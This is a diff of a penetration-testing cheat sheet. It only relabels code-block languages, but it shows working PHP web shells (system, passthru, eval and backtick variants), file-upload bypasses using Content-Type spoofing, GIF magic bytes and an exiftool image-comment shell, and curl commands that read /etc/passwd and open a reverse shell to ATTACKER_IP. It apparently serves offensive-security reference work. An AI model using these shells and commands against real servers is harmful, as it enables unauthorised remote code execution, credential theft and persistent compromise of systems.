@@ -40,13 +40,13 @@ PHP examples require a PHP execution path. Diagnostic handlers below use fixed c
 <summary>Minimal Single-Language Web Shells</summary>
 
 {% code title="Save as shell.php on an Apache/PHP target; request /shell.php?cmd=id" overflow="wrap" %}
-```text
+```php
 <?php system($_GET['cmd']); ?>
 ```
 {% endcode %}
 
 {% code title="PHP — shell_exec returns output; pair with echo to display" overflow="wrap" %}
-```text
+```php
 <?php echo shell_exec($_REQUEST['c']); ?>
 ```
 {% endcode %}
@@ -88,13 +88,13 @@ require('http').createServer((q,r)=>require('child_process').exec(require('url')
 <summary>system() One-Liner Shells</summary>
 
 {% code title="Try when other exec functions are disabled in php.ini disable_functions" overflow="wrap" %}
-```text
+```php
 <?php passthru($_GET['cmd']); ?>
 ```
 {% endcode %}
 
 {% code title="PHP — backticks are an alias for shell_exec()" overflow="wrap" %}
-```text
+```php
 <?php echo `$_GET[cmd]`; ?>
 ```
 {% endcode %}
@@ -106,13 +106,13 @@ require('http').createServer((q,r)=>require('child_process').exec(require('url')
 {% endcode %}
 
 {% code title="PHP — wraps output in &lt;pre&gt; for clean browser display" overflow="wrap" %}
-```text
+```php
 <?php if(isset($_GET['cmd'])){echo '<pre>';$c=$_GET['cmd'];system($c);echo '</pre>';} ?>
 ```
 {% endcode %}
 
 {% code title="POST x=system(&#x27;id&#x27;); to it — flexible but executes raw PHP" overflow="wrap" %}
-```text
+```php
 <?php eval($_POST['x']); ?>
 ```
 {% endcode %}
@@ -172,7 +172,7 @@ POST /upload  ...  Content-Disposition: form-data; name="file"; filename="shell.
 <summary>Content-Type &amp; Magic-Byte Bypasses</summary>
 
 {% code title="Edit the multipart sub-part header in Burp Repeater" overflow="wrap" %}
-```text
+```http
 Content-Type: image/jpeg   (on the multipart part for shell.php)
 ```
 {% endcode %}
@@ -190,7 +190,7 @@ GIF89a;\n<?php system($_GET['cmd']); ?>
 {% endcode %}
 
 {% code title="Strongest image-shell bypass — survives re-validation and getimagesize()" overflow="wrap" %}
-```text
+```bash
 exiftool -Comment='<?php system($_GET["cmd"]); ?>' real.jpg -o shell.php.jpg
 ```
 {% endcode %}
@@ -202,25 +202,25 @@ exiftool -Comment='<?php system($_GET["cmd"]); ?>' real.jpg -o shell.php.jpg
 <summary>Post-Upload Execution &amp; Usage</summary>
 
 {% code title="First request after upload — verify RCE with id/whoami" overflow="wrap" %}
-```text
+```bash
 curl 'http://target/uploads/shell.php?cmd=id'
 ```
 {% endcode %}
 
 {% code title="Stealthier than GET; for shell.php with $_REQUEST[&#x27;c&#x27;] or $_POST[&#x27;c&#x27;]" overflow="wrap" %}
-```text
+```bash
 curl -s 'http://target/shell.php' --data 'c=cat /etc/passwd'
 ```
 {% endcode %}
 
 {% code title="Start listener first: nc -lvnp 4444; upgrades web shell to a TTY" overflow="wrap" %}
-```text
+```bash
 curl 'http://target/shell.php?cmd=bash%20-c%20%27bash%20-i%20%3E%26%20/dev/tcp/ATTACKER_IP/4444%200%3E%261%27'
 ```
 {% endcode %}
 
 {% code title="Tomcat pathinfo and IIS semicolon (;) parsing quirks" overflow="wrap" %}
-```text
+```bash
 curl 'http://target/shell.jsp.jpg/.jsp?cmd=whoami'   (semicolon/path trick: /shell.jsp;.jpg)
 ```
 {% endcode %}
